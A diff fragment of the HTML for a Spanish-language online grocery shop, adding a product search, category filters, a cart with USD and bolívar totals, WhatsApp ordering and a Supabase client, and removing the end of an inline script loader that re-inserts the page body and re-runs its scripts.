+        <!-- Centro: Buscador, Categorías y Productos -->
+        <section class="content-center">
+            <div class="controls-container">
+                <div class="search-box">
+                    <input type="text" id="searchInput" placeholder="Buscar productos..." onkeyup="filterProducts()">
+                </div>
+                <div class="category-buttons">
+                    <button class="btn-cat active" onclick="filterCategory('todos', event)">Todos</button>
+                    <button class="btn-cat" onclick="filterCategory('viveres', event)">Víveres</button>
+                    <button class="btn-cat" onclick="filterCategory('refrescos', event)">Refrescos</button>
+                    <button class="btn-cat" onclick="filterCategory('helados', event)">Helados</button>
+                    <button class="btn-cat" onclick="filterCategory('chucherias', event)">Chucherías</button>
+                    <button class="btn-cat" onclick="filterCategory('limpieza', event)">Limpieza</button>
+                    <button class="btn-cat" onclick="filterCategory('charcuteria', event)">Charcutería</button>
+                    <button class="btn-cat" onclick="filterCategory('aseo', event)">Aseo Personal</button>
+                </div>
+            </div>
 
-/* Copy allowed head elements (scripts already extracted) */
-if(_h){
-  var DoHkJ4=document.createElement('div');
-  DoHkJ4.innerHTML=_h.replace(/<title[^>]*>[\s\S]*?<\/title>/i,'');
-  while(DoHkJ4.firstChild){
-    var _n=DoHkJ4.firstChild;
-    var _tag=(_n.tagName||'').toUpperCase();
-    if(_tag==='STYLE'||_tag==='META'||_tag==='LINK'||_tag==='BASE'){
-      document.head.appendChild(_n);
-    }else{
-      DoHkJ4.removeChild(_n);
-    }
-  }
-}
+            <!-- Cuadrícula de productos inyectada por JS -->
+            <div class="grid-container" id="productsGrid">
+                <!-- Se llena dinámicamente -->
+            </div>
+        </section>
 
-/* Insert body */
-document.body.innerHTML=_b;
+        <!-- Sidebar del Carrito (Escritorio) -->
+        <aside class="cart-sidebar" id="cartSidebar" style="display: none;">
+            <div class="cart-header">
+                <h2>Carrito</h2>
+                <span class="badge-count" id="carrito-contador-badge">0</span>
+            </div>
+            <div class="cart-items-container" id="lista-carrito">
+                <!-- Items del carrito -->
+            </div>
+            <div class="cart-footer">
+                <div class="cart-totals">
+                    <div class="total-row">
+                        <span>Total USD:</span>
+                        <span class="highlight-price-usd">$<span id="carrito-total-usd">0.00</span></span>
+                    </div>
+                    <div class="total-row bs-row">
+                        <span>Total Bs:</span>
+                        <span class="highlight-price-bs">Bs. <span id="carrito-total-bs">0.00</span></span>
+                    </div>
+                </div>
+                <div class="cart-actions">
+                    <button class="btn-vaciar" onclick="vaciarCarrito()">Vaciar</button>
+                    <button class="btn-whatsapp" onclick="enviarWhatsApp()">Pedir por WhatsApp</button>
+                </div>
+            </div>
+        </aside>
 
-/* FIX4: re-execute scripts sequentially, preserving order */
-var gZt8GM=0;
-function _next(){
-  if(gZt8GM>=JSIT8M.length) return;
-  var GjNuQI=JSIT8M[gZt8GM++];
-  var KYLWRp=document.createElement('script');
-  var h37pCH=GjNuQI[2]||{};
-  for(var urxI8C in h37pCH){
-    try{ KYLWRp.setAttribute(urxI8C,h37pCH[urxI8C]); }catch(_e){}
-  }
-  if(GjNuQI[0]){
-    KYLWRp.src=GjNuQI[1];
-    KYLWRp.async=false;
-    KYLWRp.onload=KYLWRp.onerror=function(){ _next(); };
-    document.body.appendChild(KYLWRp);
-  }else{
-    KYLWRp.textContent=GjNuQI[1];
-    document.body.appendChild(KYLWRp);
-    _next();
-  }
-}
-_next();
-}
+    </main>
 
-/* FIX1: guard against running before DOM is ready */
-if(document.readyState==='loading'){
-  document.addEventListener('DOMContentLoaded',_run);
-}else{
-  _run();
-}
-})();</script>
+    <!-- Barra Inferior Flotante (Móvil) -->
+    <nav class="mobile-bottom-nav">
+        <a href="#" class="nav-item active" onclick="cerrarCarritoMovil(); return false;">
+            <i class="fas fa-store"></i>
+            <span>Tienda</span>
+        </a>
+        <a href="#" class="nav-item" onclick="abrirCarritoMovil(); return false;">
+            <i class="fas fa-shopping-cart"></i>
+            <span>Carrito</span>
+            <span class="mobile-badge" id="mobile-badge" style="display: none;">0</span>
+        </a>
+    </nav>
+
+    <!-- Modal del Carrito para Móviles -->
+    <div id="mobileCartModal" class="mobile-cart-modal" style="display: none;">
+        <div class="mobile-cart-header">
+            <button class="btn-back" onclick="cerrarCarritoMovil()"><i class="fas fa-arrow-left"></i></button>
+            <h2>Tu Carrito</h2>
+        </div>
+        <div id="mobileCartBodyContent" class="mobile-cart-body">
+            <!-- Contenido dinámico para móvil -->
+        </div>
+    </div>
+
+    <!-- Footer -->
+    <footer class="footer">
+        <p>&copy; 2026 Mi Tienda Online. Todos los derechos reservados.</p>
+    </footer>
+
+    <!-- Supabase JS Client -->
+    <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+    <script src="script.js"></script>
 </body>
 </html>
